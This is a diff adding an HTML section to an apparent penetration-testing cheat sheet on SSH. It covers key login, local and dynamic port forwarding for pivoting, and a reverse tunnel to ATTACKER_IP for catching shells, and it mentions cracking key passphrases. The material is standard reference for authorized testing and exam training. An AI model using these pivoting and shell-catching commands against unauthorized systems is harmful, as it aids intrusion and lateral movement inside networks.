@@ -1,0 +1,32 @@
+<section class="tool-section" id="ssh" data-category="Linux">
+  <div class="section-header">
+    <div class="section-icon">🔒</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Linux</div>
+      <h1 class="section-title">SSH</h1>
+      <div class="section-desc">Secure Shell — encrypted remote access and essential tunneling/forwarding for penetration testing.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span></div>
+    </div>
+  </div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="ssh user@10.10.10.10 -i id_rsa" data-desc="SSH with private key">
+      <div class="cmd-card-header"><span class="cmd-label">SSH with Private Key</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'ssh user@10.10.10.10 -i id_rsa')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">ssh user@10.10.10.10 -i id_rsa
+# Fix permissions if needed:
+chmod 600 id_rsa</div><div class="cmd-desc">Private key must have restrictive permissions (600). If key is encrypted, use John to crack the passphrase.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="ssh -L 8080:192.168.1.10:80 user@10.10.10.10" data-desc="Local port forwarding through SSH">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ Local Port Forward</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'ssh -L 8080:192.168.1.10:80 user@10.10.10.10')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">ssh -L 8080:192.168.1.10:80 user@10.10.10.10</div><div class="cmd-desc">Forward localhost:8080 → internal 192.168.1.10:80 via SSH host. Access internal web servers directly in browser via <code>http://localhost:8080</code>.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="ssh -D 1080 user@10.10.10.10" data-desc="Dynamic SOCKS proxy via SSH">
+      <div class="cmd-card-header"><span class="cmd-label">Dynamic SOCKS Proxy</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'ssh -D 1080 user@10.10.10.10')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">ssh -D 1080 user@10.10.10.10
+# Then use proxychains or browser SOCKS proxy at 127.0.0.1:1080</div><div class="cmd-desc">Creates SOCKS5 proxy — route all traffic through SSH host. Update proxychains.conf with <code>socks5 127.0.0.1 1080</code>.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="ssh -R 4444:127.0.0.1:4444 user@ATTACKER_IP" data-desc="Reverse SSH tunnel for catching shells">
+      <div class="cmd-card-header"><span class="cmd-label">Reverse Tunnel (Shell Catch)</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'ssh -R 4444:127.0.0.1:4444 user@ATTACKER_IP')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">ssh -R 4444:127.0.0.1:4444 user@ATTACKER_IP</div><div class="cmd-desc">Expose attacker's local port through the target SSH session. Useful when target can't reach attacker directly but can SSH out.</div></div>
+    </div>
+  </div>
+</section>
